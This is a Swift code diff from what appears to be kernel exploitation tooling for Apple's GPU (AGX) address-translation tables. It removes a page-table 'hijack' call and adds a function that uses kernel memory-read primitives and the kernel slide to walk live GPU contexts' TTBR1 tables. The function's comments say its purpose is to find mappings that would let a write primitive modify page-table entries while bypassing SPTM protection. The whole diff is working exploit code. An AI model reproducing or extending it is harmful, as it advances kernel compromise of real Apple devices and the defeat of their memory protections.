@@ -202,14 +202,7 @@ final class AGXUATProbe {
             agxTransport()
             agxObjectGraph(vaA: vaA, vaB: vaB)
             agxUATWalk(vaA: vaA, vaB: vaB, vaC: vaC)
-            if let wrPSO {
-                agxUATHijack(a: a, b: b, c: c,
-                             vaA: vaA, vaB: vaB, vaC: vaC,
-                             mA: K.markerA, queue: queue,
-                             pso: pso, wrPSO: wrPSO)
-            } else {
-                emit("TTB: wr64 pipeline unavailable; no hijack test")
-            }
+            agxTTBR1Search(a: a, vaA: vaA, mA: K.markerA)
             emit("DIAG: done")
             return
         }
@@ -833,6 +826,85 @@ final class AGXUATProbe {
             return
         }
         emit("TTB: no live context found")
+    }
+
+    /// Read-only: scan the live context's TTBR1 (bit 39 = 1) tables for a 2 MB
+    /// block mapping that covers one of the page-table pages we know by PA.
+    /// The firmware maps the UAT pool in the GPU kernel half; a wr64 store
+    /// through such a VA would update a PTE without SPTM.
+    private func agxTTBR1Search(a: MTLBuffer, vaA: UInt64, mA: UInt32) {
+        let slide = laramgr.shared.kernslide != 0 ? laramgr.shared.kernslide : ds_get_kernel_slide()
+        emit("T1: start")
+        let rt = kread64(K.uatPhysRangeGlobal &+ slide)
+        guard isKernelPtr(rt) else { emit("T1: no range table"); return }
+        var ranges: [PhysRange] = []
+        var off = 0
+        while off < 0x100 && ranges.count < 16 {
+            let start = kread64(rt &+ UInt64(off))
+            let virt = kread64(rt &+ UInt64(off + 8))
+            let pages = UInt64(kread32(rt &+ UInt64(off + 0x10)))
+            if start == 0 && virt == 0 && pages == 0 { break }
+            if pages != 0 && pages < 0x100000 && start != 0 && isKernelPtr(virt) {
+                ranges.append(PhysRange(start: start, virt: virt, pages: pages))
+            }
+            off += 0x18
+        }
+        let tb = kread64(K.uatRegionGlobals &+ slide &+ 0x10)
+        guard isKernelPtr(tb) else { emit("T1: no TTBAT"); return }
+
+        let want = (UInt64(mA) << 32) | UInt64(mA)
+        let pcA = (vaA >> 36) & 7
+        let pdA = (vaA >> 25) & 0x7ff
+        let ptA = (vaA >> 14) & 0x7ff
+
+        for ctx in 0..<64 {
+            let slot = tb &+ UInt64(ctx * 16)
+            let t0 = kread64(slot)
+            if t0 == 0 { continue }
+            guard let l1 = pa2va(t0 & 0x0000_ffff_ffff_fffe, ranges) else { continue }
+            let l1e = kread64(l1 &+ (pcA &* 8))
+            guard (l1e & 1) != 0 else { continue }
+            guard let l2 = pa2va(l1e & 0x0000_ffff_ffff_c000, ranges) else { continue }
+            let l2e = kread64(l2 &+ (pdA &* 8))
+            guard (l2e & 1) != 0 else { continue }
+            let l3pa = l2e & 0x0000_ffff_ffff_c000
+            guard let l3 = pa2va(l3pa, ranges) else { continue }
+            let pteA = kread64(l3 &+ (ptA &* 8))
+            guard (pteA & 1) != 0 else { continue }
+            guard let paAv = pa2va(pteA & 0x0000_ffff_ffff_c000, ranges) else { continue }
+            if kread64(paAv) != want { continue }
+
+            emit(String(format: "T1: LIVE ctx=%d L3pa=0x%llx", ctx, l3pa))
+            let t1 = kread64(slot &+ 8)
+            let base1 = t1 & 0x0000_ffff_ffff_fffe
+            emit(String(format: "T1: ttbr1=0x%llx base=0x%llx", t1, base1))
+            guard let l1_1 = pa2va(base1, ranges) else { emit("T1: TTBR1 base not in table"); return }
+            var found = false
+            var tables = 0
+            for pc in 0..<8 {
+                let e1 = kread64(l1_1 &+ UInt64(pc * 8))
+                guard (e1 & 1) != 0 else { continue }
+                guard let l2_1 = pa2va(e1 & 0x0000_ffff_ffff_c000, ranges) else { continue }
+                for pd in 0..<2048 {
+                    let e2 = kread64(l2_1 &+ UInt64(pd * 8))
+                    guard (e2 & 1) != 0 else { continue }
+                    if (e2 & 2) != 0 { tables += 1; continue }
+                    let pa = e2 & 0x0000_ffff_ffff_c000
+                    let va = 0x8000_0000_00 &+ (UInt64(pc) << 36) &+ (UInt64(pd) << 25)
+                    for (tag, target) in [("L3", l3pa), ("L2", l2e & 0x0000_ffff_ffff_c000),
+                                          ("L1", l1e & 0x0000_ffff_ffff_c000)] {
+                        if target >= pa && target < pa &+ 0x20_0000 {
+                            emit(String(format: "T1: FOUND %@ block va=0x%llx blockPA=0x%llx targetVA=0x%llx",
+                                        tag, va, pa, va &+ (target - pa)))
+                            found = true
+                        }
+                    }
+                }
+            }
+            emit(String(format: "T1: TTBR1 tables=%d blocks-found=%@", tables, found ? "yes" : "no"))
+            return
+        }
+        emit("T1: no live context")
     }
 
     private func expectedTranslator(_ slide: UInt64) -> UInt64 {
